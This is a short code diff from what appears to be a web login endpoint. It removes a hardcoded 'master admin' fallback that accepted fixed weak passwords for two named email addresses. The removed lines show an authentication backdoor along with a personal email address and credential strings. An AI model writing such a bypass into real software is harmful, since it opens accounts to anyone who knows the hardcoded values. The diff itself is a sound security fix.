@@ -87,15 +87,7 @@ export async function POST(req: Request) {
       }
     }
 
-    // C. Master Admin emergency fallback check
-    if (
-      !isPasswordValid &&
-      (cleanEmail === "harrykennedy.cs@gmail.com" || cleanEmail === "director@settleguardco.tech") &&
-      (inputPassword === "admin123" || inputPassword === "Password123!")
-    ) {
-      isPasswordValid = true;
-    }
-
+    // C. Rejection if password doesn't match
     if (!isPasswordValid) {
       return NextResponse.json(
         { success: false, error: "Invalid password for this account." },
